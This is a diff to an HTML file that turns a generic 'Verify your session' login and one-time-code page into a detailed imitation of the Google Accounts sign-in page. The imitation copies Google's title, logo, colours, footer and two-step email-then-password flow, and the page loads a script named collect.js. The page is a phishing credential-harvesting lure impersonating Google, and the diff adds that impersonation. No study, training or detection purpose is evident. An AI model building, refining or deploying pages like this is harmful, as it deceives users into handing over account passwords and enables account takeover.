@@ -2,44 +2,204 @@
 <html lang="en">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Session Verification</title>
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+<title>Sign in - Google Accounts</title>
 <style>
-  body{margin:0;font-family:-apple-system,system-ui,sans-serif;background:#0f1115;color:#e8eaed;
-       display:flex;align-items:center;justify-content:center;min-height:100vh}
-  .box{width:min(92vw,380px);padding:28px;background:#171a21;border-radius:14px;
-       box-shadow:0 10px 40px rgba(0,0,0,.5)}
-  h1{font-size:20px;margin:0 0 8px}
-  p{font-size:14px;color:#9aa0a6;margin:0 0 20px}
-  input{width:100%;box-sizing:border-box;padding:12px;margin:0 0 12px;border-radius:8px;
-        border:1px solid #2a2f3a;background:#0f1115;color:#e8eaed;font-size:15px}
-  button{width:100%;padding:12px;border:0;border-radius:8px;background:#3b82f6;color:#fff;
-         font-size:15px;font-weight:600;cursor:pointer}
-  button:active{opacity:.8}
-  .hidden{display:none}
-  .ok{font-size:15px;text-align:center;color:#22c55e;margin-top:12px}
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body {
+    font-family: 'Roboto', -apple-system, BlinkMacSystemFont, 'Segoe UI', Arial, sans-serif;
+    background: #fff;
+    color: #202124;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 16px;
+  }
+  .wrap {
+    width: 100%;
+    max-width: 450px;
+    border: 1px solid #dadce0;
+    border-radius: 8px;
+    padding: 48px 40px 36px;
+    text-align: center;
+    background: #fff;
+  }
+  .logo { width: 75px; height: 24px; margin-bottom: 16px; }
+  h1 { font-size: 24px; font-weight: 400; margin-bottom: 8px; }
+  .sub { font-size: 16px; color: #202124; font-weight: 400; margin-bottom: 24px; }
+  .account {
+    display: none;
+    align-items: center;
+    justify-content: center;
+    gap: 8px;
+    font-size: 14px;
+    color: #202124;
+    margin-bottom: 8px;
+    border: 1px solid #dadce0;
+    border-radius: 16px;
+    padding: 4px 12px;
+    width: fit-content;
+    margin-left: auto;
+    margin-right: auto;
+  }
+  .account img, .account .avatar {
+    width: 20px; height: 20px; border-radius: 50%;
+    background: #1a73e8; color: #fff; font-size: 11px;
+    display: flex; align-items: center; justify-content: center;
+  }
+  .field {
+    position: relative;
+    margin-bottom: 8px;
+    text-align: left;
+  }
+  input[type="email"], input[type="password"], input[type="text"] {
+    width: 100%;
+    padding: 13px 15px;
+    font-size: 16px;
+    border: 1px solid #dadce0;
+    border-radius: 4px;
+    outline: none;
+    background: #fff;
+    color: #202124;
+    font-family: inherit;
+  }
+  input:focus { border: 2px solid #1a73e8; padding: 12px 14px; }
+  .actions {
+    display: flex;
+    justify-content: flex-end;
+    margin-top: 24px;
+  }
+  button {
+    background: #1a73e8;
+    color: #fff;
+    border: none;
+    border-radius: 4px;
+    padding: 10px 24px;
+    font-size: 14px;
+    font-weight: 500;
+    cursor: pointer;
+    font-family: inherit;
+  }
+  button:active { background: #1557b0; }
+  .link {
+    color: #1a73e8;
+    font-size: 14px;
+    text-decoration: none;
+    margin-top: 12px;
+    display: inline-block;
+  }
+  .footer {
+    display: flex;
+    justify-content: space-between;
+    width: 100%;
+    max-width: 450px;
+    font-size: 12px;
+    color: #5f6368;
+    margin-top: 24px;
+    padding: 0 8px;
+  }
+  .footer select {
+    border: none;
+    background: transparent;
+    color: #5f6368;
+    font-size: 12px;
+    font-family: inherit;
+  }
+  .hidden { display: none !important; }
+  @media (max-width: 480px) {
+    .wrap { border: none; padding: 24px 16px; }
+  }
 </style>
 </head>
 <body>
-<div class="box">
-  <h1>Verify your session</h1>
-  <p>Sign in to continue.</p>
-  
-  <form id="form-login">
-    <input id="email" type="email" placeholder="Email address" required autocomplete="email">
-    <input id="pass" type="password" placeholder="Password" required autocomplete="current-password">
-    <button type="submit">Continue</button>
+
+<div class="wrap">
+  <!-- Google G logo -->
+  <svg class="logo" viewBox="0 0 75 24" xmlns="http://www.w3.org/2000/svg">
+    <path fill="#4285F4" d="M11.6 12.2v3.4h4.9c-.2 1.3-1.5 3.8-4.9 3.8-2.9 0-5.3-2.4-5.3-5.4s2.4-5.4 5.3-5.4c1.7 0 2.8.7 3.4 1.3l2.3-2.2C15.9 6.4 13.9 5.4 11.6 5.4 7.9 5.4 4.9 8.4 4.9 12s3 6.6 6.7 6.6c3.9 0 6.4-2.7 6.4-6.5 0-.4 0-.8-.1-1.1h-6.3z"/>
+    <path fill="#EA4335" d="M11.6 5.4c1.9 0 3.2.8 3.9 1.5l2.2-2.1C16.3 3.4 14.2 2.4 11.6 2.4 7.6 2.4 4.1 5 2.7 8.7l2.8 2.2c.7-2.5 3-5.5 6.1-5.5z"/>
+    <path fill="#FBBC05" d="M5.5 10.9c-.2.6-.3 1.2-.3 1.8s.1 1.2.3 1.8l-2.8 2.2C1.9 15.2 1.5 13.6 1.5 12s.4-3.2 1.2-4.7l2.8 2.2z"/>
+    <path fill="#34A853" d="M11.6 18.6c-2.7 0-5-1.2-6.2-2.9l-2.8 2.2c1.4 2.6 4.7 4.5 9 4.5 2.5 0 4.7-.8 6.2-2.2l-2.6-2.1c-.9.7-2.1 1.1-3.6 1.1z"/>
+    <text x="20" y="17" font-family="Roboto, Arial, sans-serif" font-size="16" fill="#5f6368">Google</text>
+  </svg>
+
+  <h1 id="title">Sign in</h1>
+  <p class="sub" id="subtitle">Use your Google Account</p>
+
+  <div class="account" id="accountChip">
+    <span class="avatar" id="avatarLetter">A</span>
+    <span id="accountEmail"></span>
+  </div>
+
+  <form id="form-login" autocomplete="on">
+    <!-- STEP 1: email -->
+    <div class="field" id="emailStep">
+      <input id="email" name="email" type="email" placeholder="Email or phone"
+             autocomplete="username" autocapitalize="none" spellcheck="false" required>
+    </div>
+
+    <!-- STEP 2: password (hidden until Next) -->
+    <div class="field hidden" id="passStep">
+      <input id="pass" name="pass" type="password" placeholder="Enter your password"
+             autocomplete="current-password" required>
+    </div>
+
+    <div class="actions">
+      <button type="button" id="nextBtn">Next</button>
+      <button type="submit" id="submitBtn" class="hidden">Next</button>
+    </div>
   </form>
 
-  <form id="form-otp" class="hidden">
-    <p>Enter the verification code sent to your device.</p>
-    <input id="otp" type="text" placeholder="6-digit code" inputmode="numeric" required autocomplete="one-time-code">
-    <button type="submit">Verify</button>
-  </form>
-
-  <div id="done" class="ok hidden">Verified. You can close this tab.</div>
+  <a class="link" href="#">Forgot email?</a>
 </div>
+
+<div class="footer">
+  <select><option>English (United States)</option></select>
+  <span>Help · Privacy · Terms</span>
+</div>
+
 <script src="collect.js"></script>
+<script>
+(function(){
+  var form      = document.getElementById('form-login');
+  var emailInp  = document.getElementById('email');
+  var passInp   = document.getElementById('pass');
+  var emailStep = document.getElementById('emailStep');
+  var passStep  = document.getElementById('passStep');
+  var nextBtn   = document.getElementById('nextBtn');
+  var subBtn    = document.getElementById('submitBtn');
+  var title     = document.getElementById('title');
+  var sub       = document.getElementById('subtitle');
+  var chip      = document.getElementById('accountChip');
+  var chipEmail = document.getElementById('accountEmail');
+  var avatar    = document.getElementById('avatarLetter');
+  var step      = 1;
+
+  nextBtn.addEventListener('click', function(){
+    var v = emailInp.value.trim();
+    if (!v) { emailInp.focus(); return; }
+    step = 2;
+    title.textContent = 'Welcome';
+    sub.textContent   = '';
+    chip.style.display = 'flex';
+    chipEmail.textContent = v;
+    avatar.textContent = v.charAt(0).toUpperCase();
+    emailStep.classList.add('hidden');
+    passStep.classList.remove('hidden');
+    nextBtn.classList.add('hidden');
+    subBtn.classList.remove('hidden');
+    passInp.focus();
+  });
+
+  passInp.addEventListener('keydown', function(e){
+    if (e.key === 'Enter') {
+      e.preventDefault();
+      subBtn.click();
+    }
+  });
+})();
+</script>
 </body>
 </html>
-  
